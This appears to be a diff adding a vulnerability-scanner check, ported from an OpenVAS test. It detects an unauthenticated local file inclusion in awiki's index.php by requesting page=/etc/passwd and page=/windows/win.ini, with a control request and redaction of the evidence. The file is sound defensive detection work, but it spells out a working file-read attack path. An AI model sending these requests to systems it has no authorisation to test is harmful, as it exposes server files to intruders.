@@ -1,0 +1,234 @@
+# awiki index.php page parameter local file inclusion (no CVE)
+#
+# awiki <= 20100125 includes the file named by the "page" query parameter of
+# index.php; the value is not filtered, so an absolute path reads any file the
+# web server user can read.
+#
+# Detection (benign, read-only), for each usual folder (/awiki, /wiki, web root):
+#   1. GET <dir>/index.php must answer 200.
+#   2. GET <dir>/index.php?page=/etc/passwd (windows/win.ini when no passwd
+#      line comes back). The content of the file in the reply confirms the
+#      inclusion. QoD 75.
+#
+# Improvements over the reference check (2011/gb_awiki_49187.nasl):
+#   - A control request (same vector, a path in an absent random directory that
+#     still ends with the file that hit) must come back WITHOUT any of these
+#     files and with the same HTTP status; a blanket responder is not reported
+#     (fail-closed).
+#   - The account name (unless "root"), password field and gecos of the uid-0
+#     line are redacted before they reach the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_awiki_49187.nasl (GPL-2.0-only).
+uid: ab6289ff-38bb-4cfe-9bd5-4b255f75f456
+name: "awiki index.php page parameter local file inclusion"
+description: |
+  Tests awiki for the unauthenticated local file inclusion in the page
+  parameter of index.php. Under the usual folders (/awiki, /wiki, the web
+  root) the feed first checks that index.php answers 200, then requests it
+  with page set to the absolute path /etc/passwd; when no passwd content
+  comes back, /windows/win.ini is tried the same way. The content of
+  the file in the reply confirms the inclusion. A control request for an
+  absent random file through the same vector must not return any of these
+  files, so a server that serves the same content on every request is not
+  reported. Only world-readable system files are read. The account name
+  (unless root), password field and gecos of the uid-0 line are redacted from
+  the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [awiki, wiki, php, lfi, local-file-inclusion, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  # ── Loop group: every following step runs once per (folder, vector) pair.
+  # Each pass resets the values it reads, so nothing is left over.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: t
+      over:
+        - {d: "/awiki"}
+        - {d: "/wiki"}
+        - {d: ""}
+
+  - id: init-base-r
+    action: set_var
+    var_name: base_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # Requests for one file through the vector of this pass.
+  - id: build-requests
+    action: script
+    code: |
+      let up = "/";
+      let absent = "/noctis-absent-" + oob_token + "/";
+      let p = t.d + "/index.php?page=";
+      let r = #{};
+      r.base = t.d + "/index.php";
+      r.passwd = #{path: p + up + "etc/passwd"};
+      r.winini = #{path: p + up + "windows/win.ini"};
+      r.ctrl_passwd = #{path: p + absent + "etc/passwd"};
+      r.ctrl_winini = #{path: p + absent + "windows/win.ini"};
+      r.label = t.d + "/index.php with the page parameter";
+      r
+    store_as: rq
+
+  - id: base-page
+    action: http_request
+    method: GET
+    path: "{{rq.base}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: base_r
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{rq.passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'base_r.status == 200'
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Windows: windows/win.ini — only when the page answered (200) and the
+  # Linux read gave nothing ────────────────────────────────────────────────
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{rq.winini.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  # ── Control: same vector, absent random directory, same file name at the
+  # end (a honeypot keying a fake file on the path suffix answers it too) ──
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl_passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != ""'
+    store_as: ctrl_r
+
+  - id: control-winini
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl_winini.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered with the same status and stayed clean) ────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "awiki index.php page parameter local file inclusion"
+        description: "An unauthenticated request to awiki with a page parameter made of the absolute path /etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw includes any other file the web server user can read."
+        remediation: "Update awiki or remove it: make index.php accept only the names of the installed pages from the page parameter, and never pass request input to include."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.label}} set to /etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-winini
+    action: match
+    source: win_file
+    pattern: "^windows/win\\.ini$"
+    condition: 'win_file != "" && ctrl_r.status != 0 && ctrl_r.status == winini_r.status && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "awiki index.php page parameter local file inclusion"
+        description: "An unauthenticated request to awiki with a page parameter made of the absolute path /windows/win.ini returned the content of win.ini, while the same request for an absent file did not. The same flaw includes any other file the web server user can read."
+        remediation: "Update awiki or remove it: make index.php accept only the names of the installed pages from the page parameter, and never pass request input to include."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.label}} set to /windows/win.ini returned the content of win.ini; control for an absent file returned no file content"
+      stop: true
